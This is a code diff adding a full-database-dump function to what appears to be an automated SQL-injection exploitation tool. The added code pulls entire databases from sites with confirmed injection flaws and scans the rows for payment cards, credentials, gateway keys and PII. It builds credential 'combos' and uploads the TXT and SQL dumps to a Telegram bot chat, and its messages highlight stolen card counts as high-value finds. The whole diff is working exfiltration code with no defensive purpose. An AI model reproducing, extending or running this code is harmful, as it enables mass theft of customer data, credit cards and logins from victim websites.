@@ -721,6 +721,235 @@ class AutoDumper:
         return parsed
 
     # ──────────────────────────────────────────────────────────
+    # Full Database Dump (v4.1)
+    # ──────────────────────────────────────────────────────────
+
+    async def full_db_dump(
+        self,
+        sqli_result,
+        session: aiohttp.ClientSession,
+        parsed_from_targeted: ParsedDumpData = None,
+    ) -> Optional[str]:
+        """
+        Dump the ENTIRE database to a single .txt file and send to Telegram.
+        
+        Called AFTER a successful targeted dump to get the full picture.
+        Uses paginated extraction for large tables.
+        
+        Args:
+            sqli_result: Confirmed SQLi vulnerability
+            session: aiohttp session
+            parsed_from_targeted: ParsedDumpData from prior targeted dump (for merge)
+            
+        Returns:
+            Path to the generated full DB .txt file, or None on failure
+        """
+        url = sqli_result.url
+        
+        # Get config values
+        max_tables = getattr(self.config, 'dumper_full_db_max_tables', 100)
+        max_rows = getattr(self.config, 'dumper_full_db_max_rows', 50000)
+        page_size = getattr(self.config, 'dumper_full_db_page_size', 500)
+        time_budget = getattr(self.config, 'dumper_full_db_timeout', 600)
+        skip_junk = getattr(self.config, 'dumper_full_db_skip_junk', True)
+        
+        logger.info(f"[FullDBDump] Starting full database dump for {url[:60]}")
+        
+        try:
+            # Execute full dump via sqli_dumper
+            dump_data = await self.dumper.full_database_dump(
+                sqli_result, session,
+                max_tables=max_tables,
+                max_rows_per_table=max_rows,
+                page_size=page_size,
+                time_budget=time_budget,
+                skip_junk=skip_junk,
+            )
+            
+            if not dump_data or not dump_data.data:
+                logger.info(f"[FullDBDump] No data extracted from {url[:60]}")
+                return None
+            
+            total_rows = sum(len(rows) for rows in dump_data.data.values())
+            total_tables = len(dump_data.data)
+            logger.info(f"[FullDBDump] Extracted {total_rows} rows from "
+                       f"{total_tables} tables")
+            
+            # Generate the full DB text file
+            domain = urlparse(url).netloc.replace(":", "_")
+            ts = datetime.now().strftime("%Y%m%d_%H%M%S")
+            txt_path = str(self.dump_dir / f"{domain}_{ts}_FULL_DB.txt")
+            
+            self.dumper.save_full_db_txt(dump_data, txt_path)
+            
+            file_size = os.path.getsize(txt_path)
+            size_mb = file_size / (1024 * 1024)
+            logger.info(f"[FullDBDump] Saved {txt_path} ({size_mb:.1f} MB)")
+            
+            # Also save as SQL dump for reimport
+            sql_path = str(self.dump_dir / f"{domain}_{ts}_FULL_DB.sql")
+            self._save_full_sql(dump_data, sql_path)
+            
+            # Deep-parse all rows through secret/PII scanners
+            if parsed_from_targeted:
+                await self._deep_parse_rows(dump_data, parsed_from_targeted)
+                self._generate_combos(dump_data, parsed_from_targeted)
+            
+            # Send to Telegram
+            await self._send_full_db_to_telegram(
+                url, dump_data, txt_path, sql_path, total_tables, total_rows
+            )
+            
+            # Persist any newly found cards/creds/keys
+            if parsed_from_targeted:
+                self._persist(parsed_from_targeted, url)
+            
+            return txt_path
+            
+        except Exception as e:
+            logger.error(f"[FullDBDump] Failed for {url[:60]}: {e}", exc_info=True)
+            return None
+
+    def _save_full_sql(self, dump_data, sql_path: str):
+        """Save full database as SQL INSERT statements."""
+        try:
+            with open(sql_path, 'w', encoding='utf-8') as f:
+                f.write(f"-- Full Database Dump\n")
+                f.write(f"-- Source: {dump_data.url}\n")
+                f.write(f"-- DBMS: {dump_data.dbms}\n")
+                f.write(f"-- Database: {dump_data.database}\n")
+                f.write(f"-- Timestamp: {dump_data.timestamp}\n")
+                f.write(f"-- Tables: {len(dump_data.data)}\n")
+                total = sum(len(r) for r in dump_data.data.values())
+                f.write(f"-- Total rows: {total}\n\n")
+                
+                for table, rows in dump_data.data.items():
+                    if not rows:
+                        continue
+                    
+                    cols = list(rows[0].keys())
+                    f.write(f"\n-- Table: {table} ({len(rows)} rows, "
+                           f"{len(cols)} columns)\n")
+                    
+                    # CREATE TABLE hint (best-effort, VARCHAR for all)
+                    f.write(f"-- CREATE TABLE `{table}` (\n")
+                    for col in cols:
+                        f.write(f"--   `{col}` TEXT,\n")
+                    f.write(f"-- );\n\n")
+                    
+                    for row in rows:
+                        vals = []
+                        for c in cols:
+                            v = row.get(c)
+                            if v is None or str(v).upper() == "NULL":
+                                vals.append("NULL")
+                            else:
+                                escaped = str(v).replace("\\", "\\\\").replace("'", "\\'")
+                                vals.append(f"'{escaped}'")
+                        cols_str = ", ".join(f"`{c}`" for c in cols)
+                        vals_str = ", ".join(vals)
+                        f.write(f"INSERT INTO `{table}` ({cols_str}) VALUES ({vals_str});\n")
+                    f.write("\n")
+        except Exception as e:
+            logger.debug(f"[FullDBDump] SQL write error: {e}")
+
+    async def _send_full_db_to_telegram(
+        self, url: str, dump_data, txt_path: str, sql_path: str,
+        total_tables: int, total_rows: int,
+    ):
+        """Send the full DB dump summary + files to Telegram."""
+        try:
+            import html as _html
+            
+            # Summary message
+            file_size = os.path.getsize(txt_path) / (1024 * 1024)
+            
+            table_summary = []
+            for table, rows in sorted(dump_data.data.items(),
+                                       key=lambda x: len(x[1]), reverse=True)[:20]:
+                cols = list(rows[0].keys()) if rows else []
+                table_summary.append(
+                    f"  • <b>{_html.escape(table)}</b>: "
+                    f"{len(rows)} rows, {len(cols)} cols"
+                )
+            
+            msg = (
+                f"🗄 <b>FULL DATABASE DUMP</b>\n\n"
+                f"🌐 <code>{_html.escape(url[:80])}</code>\n"
+                f"💾 DBMS: <b>{dump_data.dbms}</b>\n"
+                f"📁 Database: <b>{_html.escape(dump_data.database or 'unknown')}</b>\n\n"
+                f"📊 <b>{total_tables}</b> tables | "
+                f"<b>{total_rows:,}</b> rows | "
+                f"<b>{file_size:.1f} MB</b>\n\n"
+                f"<b>Tables:</b>\n"
+                + "\n".join(table_summary)
+            )
+            
+            if len(dump_data.data) > 20:
+                msg += f"\n  ... +{len(dump_data.data) - 20} more tables"
+            
+            # Highlight high-value findings
+            if dump_data.card_data:
+                msg += f"\n\n💳 <b>{len(dump_data.card_data)} card entries found!</b>"
+            if dump_data.credentials:
+                msg += f"\n🔐 <b>{len(dump_data.credentials)} credential entries found!</b>"
+            if dump_data.gateway_keys:
+                msg += f"\n🔑 <b>{len(dump_data.gateway_keys)} gateway keys found!</b>"
+            
+            await self.reporter._send_long_message(msg)
+            
+            # Send TXT file
+            await self._upload_file_to_telegram(txt_path, "📄 Full DB (TXT)")
+            
+            # Send SQL file (if not too large)
+            if os.path.exists(sql_path):
+                sql_size = os.path.getsize(sql_path)
+                if sql_size <= 50 * 1024 * 1024:  # 50MB Telegram limit
+                    await self._upload_file_to_telegram(sql_path, "📄 Full DB (SQL)")
+                else:
+                    logger.info(f"[FullDBDump] SQL file too large for Telegram "
+                               f"({sql_size / 1024 / 1024:.1f} MB)")
+                    await self.reporter._send_message(
+                        f"⚠️ SQL dump too large for Telegram "
+                        f"({sql_size / 1024 / 1024:.1f} MB) — saved locally: "
+                        f"<code>{os.path.basename(sql_path)}</code>"
+                    )
+        except Exception as e:
+            logger.error(f"[FullDBDump] Telegram send error: {e}", exc_info=True)
+
+    async def _upload_file_to_telegram(self, file_path: str, caption: str):
+        """Upload a file to Telegram as a document."""
+        try:
+            import aiohttp as _aiohttp
+            
+            file_size = os.path.getsize(file_path)
+            if file_size == 0 or file_size > 50 * 1024 * 1024:
+                return
+            
+            filename = os.path.basename(file_path)
+            api_url = f"https://api.telegram.org/bot{self.config.telegram_bot_token}"
+            _chat_id = (self.config.telegram_group_id
+                       or self.config.telegram_chat_id)
+            
+            async with _aiohttp.ClientSession() as upload_session:
+                with open(file_path, 'rb') as f:
+                    form = _aiohttp.FormData()
+                    form.add_field('chat_id', str(_chat_id))
+                    form.add_field('document', f, filename=filename)
+                    form.add_field('caption', f"{caption}: {filename}"[:1024])
+                    
+                    async with upload_session.post(
+                        f"{api_url}/sendDocument", data=form,
+                    ) as resp:
+                        if resp.status == 200:
+                            logger.info(f"[FullDBDump] Sent {filename} to Telegram")
+                        else:
+                            err = await resp.text()
+                            logger.warn(f"[FullDBDump] Telegram upload failed: {err[:200]}")
+        except Exception as e:
+            logger.error(f"[FullDBDump] Upload error: {e}")
+
+    # ──────────────────────────────────────────────────────────
     # Deep row parsing
     # ──────────────────────────────────────────────────────────
 
